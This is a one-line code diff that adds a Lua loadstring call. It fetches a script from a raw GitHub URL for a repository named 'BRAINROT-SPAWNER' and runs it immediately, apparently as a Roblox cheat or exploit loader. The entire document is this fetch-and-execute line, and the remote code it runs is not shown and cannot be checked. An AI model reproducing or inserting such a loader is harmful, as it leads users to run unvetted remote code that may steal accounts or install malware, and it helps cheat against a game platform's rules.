@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/orasyu1/BRAINROT-SPAWNER/refs/heads/main/SPAWNER"))()
